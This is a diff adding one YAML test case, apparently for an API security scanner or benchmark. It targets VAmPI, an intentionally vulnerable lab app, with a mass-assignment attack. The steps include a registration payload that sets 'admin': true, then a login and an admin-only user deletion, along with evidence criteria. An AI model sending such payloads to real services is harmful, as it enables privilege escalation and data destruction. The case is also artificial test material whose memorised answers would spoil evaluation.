@@ -1,0 +1,27 @@
+- id: mass-assignment-admin
+  target: vampi
+  base_url: http://localhost:5000
+  endpoint: /users/v1/register
+  method: POST
+  vulnerability: API3:2023 - Broken Object Property Level Authorization
+  finding_type: mass_assignment
+  required_auth: none
+  attacker_role: unauthenticated
+  expected_result: vulnerable
+  severity: critical
+  prerequisites:
+    - "GET /createdb"
+  steps:
+    - 'POST /users/v1/register: {"username": "eviladmin", "password": "Passw0rd!", "email": "evil@example.com", "admin": true}'
+    - "GET /users/v1/_debug and locate eviladmin"
+    - "POST /users/v1/login as eviladmin -> token_admin"
+    - "DELETE /users/v1/name2 with token_admin"
+  evidence_required:
+    - "registration returns 200/201"
+    - '_debug shows eviladmin with "admin": true'
+    - "the admin-only DELETE returns 200/success with eviladmin's token"
+  disconfirming_evidence:
+    - 'admin field ignored (_debug shows "admin": false)'
+    - "DELETE returns 401 Only Admins may delete users!"
+  verification_status: verified_live
+  notes: "Storing the flag alone is not proof - the privileged action must succeed."
